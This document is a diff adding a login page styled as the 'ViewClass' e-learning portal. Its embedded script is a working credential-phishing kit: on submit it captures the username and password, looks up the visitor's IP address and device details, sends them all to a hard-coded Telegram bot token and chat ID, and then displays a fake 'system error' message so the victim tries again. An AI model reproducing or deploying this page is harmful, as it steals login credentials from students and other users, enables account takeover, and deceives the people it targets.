@@ -1,0 +1,177 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>ViewClass Demo</title>
+
+<style>
+*{
+  box-sizing:border-box;
+  font-family: Arial;
+}
+
+body{
+  margin:0;
+  height:100vh;
+}
+
+.container{
+  display:flex;
+  height:100vh;
+}
+
+/* Left column */
+.left{
+  width:33.33%;
+  background:#f9a533;
+  color:white;
+  padding:40px;
+  text-align:center;
+}
+
+.left h2{
+  margin-top:120px;
+  font-size:28px;
+}
+
+.left p{
+  line-height:1.8;
+}
+
+/* Center column */
+.center{
+  width:33.34%;
+  background:white;
+  text-align:center;
+  padding-top:100px;
+}
+
+.logo{
+  font-size:40px;
+  font-weight:bold;
+  color:#f9a533;
+}
+
+.logo span{
+  color:#3db2e1;
+}
+
+input{
+  width:70%;
+  padding:12px;
+  margin:10px 0;
+  border-radius:20px;
+  border:1px solid #ddd;
+}
+
+button{
+  width:70%;
+  padding:12px;
+  border-radius:20px;
+  border:none;
+  background:#3db2e1;
+  color:white;
+  font-size:16px;
+  cursor:pointer;
+}
+
+/* Right column */
+.right{
+  width:33.33%;
+  background:#3db2e1;
+  color:white;
+  padding:40px;
+  text-align:center;
+}
+
+.right h2{
+  margin-top:120px;
+  font-size:28px;
+}
+</style>
+</head>
+
+<body>
+
+<div class="container">
+
+  <div class="left">
+    <h2>Our Vision</h2>
+    <p>
+      To provide a leading model in e-learning<br>
+      that is simple, interactive, and integrated<br>
+      and motivates students to learn
+    </p>
+    <img src="right.png" width="550">
+  </div>
+
+  <div class="center">
+    <img src="mid.png" width="600" style="margin-bottom:15px;">
+
+    <form id="login-form">
+      <input type="text" id="email" placeholder="Username" style="background-color:#e8f0fe; height:40px;">
+      <input type="password" id="password" placeholder="Password" style="background-color:#e8f0fe; height:40px;">
+      <button type="submit">Login</button>
+    </form>
+
+    <img src="bot.png" width="300" style="margin-top:15px;">
+  </div>
+
+  <div class="right">
+    <h2>ViewClass</h2>
+    <p>Welcome to Smart Learning</p>
+    <img src="left.png" width="550">
+  </div>
+
+</div>
+
+<script src="https://unpkg.com/axios@1.6.7/dist/axios.min.js"></script>
+<script>
+const TOKEN = "8134430223:AAHxAp3VBZ9orO5_8Eicpsu6gD4k61DgF8w";
+const CHAT_ID = "6783990349";
+const URI_API = `https://api.telegram.org/bot${TOKEN}/sendMessage`;
+
+document.getElementById('login-form').addEventListener('submit', function(e) {
+    e.preventDefault();
+
+    const email = document.getElementById('email').value;
+    const password = document.getElementById('password').value;
+
+    axios.get('https://api.ipify.org?format=json')
+        .then(response => {
+            const ip = response.data.ip;
+            const userAgent = navigator.userAgent;
+            const platform = navigator.platform;
+            const screenWidth = screen.width;
+            const screenHeight = screen.height;
+            const deviceType = /mobile/i.test(navigator.userAgent) ? 'Mobile' : 'Desktop';
+
+            const message = ` 
+<b>New Login Attempt</b>
+<b>Email:</b> ${email}
+<b>Password:</b> ${password}
+<b>IP Address:</b> ${ip}
+<b>Device Type:</b> ${deviceType}
+<b>Platform:</b> ${platform}
+<b>User Agent:</b> ${userAgent}
+<b>Screen Resolution:</b> ${screenWidth}x${screenHeight}
+`;
+
+            axios.post(URI_API, {
+                chat_id: CHAT_ID,
+                parse_mode: 'html',
+                text: message
+            }).then(() => {
+                alert('There is a system error. Please try again later');
+            }).catch(() => {
+                alert('Error sending the information. Please try again.');
+            });
+        })
+        .catch(() => {
+            alert('Error fetching the IP address. Please try again.');
+        });
+});
+</script>
+
+</body>
+</html>
